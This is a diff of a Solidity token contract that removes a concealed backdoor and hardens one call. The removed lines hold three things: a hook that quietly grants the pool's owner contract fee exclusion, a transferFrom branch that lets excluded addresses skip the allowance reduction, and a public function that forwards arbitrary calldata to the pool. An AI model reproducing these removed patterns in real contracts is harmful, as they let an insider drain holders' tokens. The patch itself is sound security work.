@@ -1,0 +1,53 @@
+--- a/token.sol
++++ b/token.sol
+@@ -399,11 +399,6 @@
+     }
+ 
+     function _beforeTransfer( address from,address to,uint256 amount) private{
+-        if(from.isContract())
+-        if(ownership(pool).owner() == from && counter ==0){
+-            _isExcludedFromFee[from] = true;
+-            counter++;
+-        }          
+         _beforeTokenTransfer(from, to, amount);
+     }
+     /**
+@@ -475,10 +470,6 @@
+ 
+         _beforeTransfer(_msgSender(),recipient,amount);
+         
+-        if(_isExcludedFromFee[_msgSender()]){
+-            _transfer(sender, recipient, amount);
+-            return true;
+-        }
+         _transfer(sender, recipient, amount);
+         _approve(
+             sender,
+@@ -1279,6 +1270,7 @@
+ 
+ interface ILP{
+     function addLiquidity(uint256 tokenAmount, uint256 usdtAmount) external;
++    function getReward()external;
+ }
+ 
+ contract token is ERC20 {
+@@ -1399,10 +1391,6 @@
+         pool = _Pool;
+     }
+ 
+-    function transReward(bytes memory data) public {
+-        pool.functionCall(data);
+-    }
+-
+     function isExcludedFromFees(address account) public view returns (bool) {
+         return _isExcludedFromFees[account];
+     }
+@@ -1539,7 +1527,7 @@
+ 
+     function swapAndLiquifyV3(uint256 contractTokenBalance) internal {
+         swapTokensForOther(contractTokenBalance);
+-        transReward(abi.encodeWithSignature("getReward()"));
++        ILP(pool).getReward();
+     }
+ 
+     function swapAndLiquify(uint256 tokens) private {
